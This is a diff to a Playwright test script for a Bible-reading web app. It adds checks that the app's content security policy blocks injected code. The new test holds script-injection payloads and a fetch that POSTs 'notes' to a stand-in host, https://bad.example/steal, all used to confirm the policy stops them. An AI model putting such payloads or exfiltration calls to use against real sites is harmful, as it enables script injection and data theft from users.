@@ -54,6 +54,11 @@ def dialog(p):
  return p.locator('[role=dialog]:visible').evaluate_all("es=>es.map(e=>[e.getAttribute('aria-label'),e.innerText.slice(0,120)])")
 with sync_playwright() as pw:
  b=pw.chromium.launch(executable_path=os.environ.get('VERBO_TEST_CHROMIUM') or None)
+ # Every page in this run reports anything the content security policy stops: the app's own work must never be stopped.
+ csp_hits=[];_ctx=b.new_context
+ def _new_context(*a,**k):
+   c=_ctx(*a,**k);c.on('console',lambda m:csp_hits.append(m.text[:300]) if 'Content Security Policy' in m.text else None);return c
+ b.new_context=_new_context
  for theme,width in [('paper',390),('white',320),('dark',390),('dark',1024)]:
   c,p=init(b,theme,width)
   tok=p.locator('.vb').evaluate("e=>Object.fromEntries(['bg','surface','chip','ink','ink2','muted','primary','on-primary','control','tint','ok','ok-tint','ref','ent','word'].map(k=>[k,getComputedStyle(e).getPropertyValue('--'+k).trim()]))")
@@ -376,6 +381,16 @@ with sync_playwright() as pw:
  d.get_by_role('button',name='Hear Shemuel Alef',exact=True).click();assert p.evaluate("__said.pop().endsWith('|he-IL')")
  d.locator('.bgab').click();p.locator('.bkoc:visible',has_text='Shemuel Alef').wait_for();print('Hebrew and Greek book names PASS',flush=True)
  c.close()
+ # The policy lets the app work, and stops code or connections slipped into the page.
+ assert not csp_hits,csp_hits[:5]
+ c=b.new_context(viewport={'width':390,'height':844},timezone_id='Asia/Manila',service_workers='block');p=c.new_page();p.set_default_timeout(20000);asked=[];p.on('request',lambda r:asked.append(r) if 'bad.example' in r.url else None)
+ p.add_init_script("localStorage.setItem('verbo-welcomed','1');");p.goto(URL,wait_until='domcontentloaded');p.locator('.hqc').wait_for()
+ r=p.evaluate("""async()=>{window.__bad=0;const d=document.createElement('div');document.body.append(d);d.innerHTML='<img src="data:,x" onerror="window.__bad++"><img src="https://bad.example/i.png?x=1"><a id="xj" href="javascript:window.__bad++">x</a><iframe src="https://bad.example/f"></iframe>';
+  const s=document.createElement('script');s.textContent='window.__bad++';document.body.append(s);const t=document.createElement('script');t.src='https://bad.example/a.js';document.body.append(t);d.querySelector('#xj').click();
+  let sent=true;try{await fetch('https://bad.example/steal',{method:'POST',body:'notes'})}catch(e){sent=false}
+  await new Promise(r=>setTimeout(r,600));d.remove();return [window.__bad,sent]}""")
+ assert r==[0,False],r;asked=[(u.url,u.failure) for u in asked];assert all('csp' in str(w).lower() for _,w in asked),asked;print('Content security policy stops slipped-in code and connections PASS',flush=True)
+ csp_hits.clear();c.close()
  # The Study drawer still opens with one tap, at its usual height and motion.
  c=b.new_context(viewport={'width':390,'height':844},timezone_id='Asia/Manila',service_workers='block');p=c.new_page();p.set_default_timeout(20000);p.on('pageerror',lambda e:page_errors.append(str(e)))
  p.add_init_script("localStorage.setItem('verbo-welcomed','1');");p.goto(URL,wait_until='domcontentloaded');p.locator('.hqc').get_by_role('button',name=re.compile('^(Start|Continue)$')).click();p.locator('.rtop').wait_for()
@@ -401,6 +416,7 @@ with sync_playwright() as pw:
  print('Actual service-worker cache: reload and read John 1 offline PASS',flush=True)
  c.close()
  assert not page_errors, page_errors
+ assert not csp_hits, csp_hits[:5]
  b.close()
 server.shutdown()
 site.cleanup()
